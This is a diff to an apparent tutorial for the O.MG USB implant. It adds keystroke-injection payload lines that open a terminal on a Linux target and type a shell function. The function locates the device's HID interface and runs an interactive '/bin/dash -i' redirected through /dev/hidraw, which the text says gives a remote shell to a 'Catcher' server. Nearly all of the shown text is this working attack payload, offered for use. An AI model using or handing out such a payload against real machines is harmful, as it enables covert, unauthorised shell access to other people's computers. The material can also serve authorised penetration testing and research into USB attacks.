@@ -108,7 +108,7 @@ For this tutorial we'll be using Ubuntu 22.04, all actions need to be preformed 
 - Launch the shell:
   
   ```bash
- /bin/sh < /dev/hidraw3 > /dev/hidraw3 2>&1
+ /bin/sh -i < /dev/hidraw3 > /dev/hidraw3 2>&1
   ```
 
   This will not return any messages if successful. Now, your Linux device has initiated a Remote Shell via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
@@ -138,10 +138,11 @@ We can turn the separate commands into a simple function expanded out for verbos
 
 ```bash
 launchstshell(){
+	RSHELL="/bin/dash"
 	HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
 	if [ ! -z "$HIDDEV" ]; then
 		echo "launching shell on /dev/$HIDDEV"
-		/bin/sh < /dev/$HIDDEV > /dev/$HIDDEV 2>&1
+		$RSHELL -c "$RSHELL -i < /dev/$HIDDEV > /dev/$HIDDEV 2>&1"
 	else 
 		echo "Unable to launch shell, no known device"
 	fi
@@ -151,12 +152,17 @@ launchstshell(){
 This can then be taken to a payload:
 
 ```
+DELAY 1000
+GUI
+DELAY 500
+STRINGLN Terminal
 STRINGLN_BLOCK
 launchstshell(){
+	RSHELL="/bin/dash"
 	HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
 	if [ ! -z "$HIDDEV" ]; then
 		echo "launching shell on /dev/$HIDDEV"
-		/bin/sh < /dev/$HIDDEV > /dev/$HIDDEV 2>&1
+		$RSHELL -c "$RSHELL -i < /dev/$HIDDEV > /dev/$HIDDEV 2>&1"
 	else 
 		echo "Unable to launch shell, no known device"
 	fi
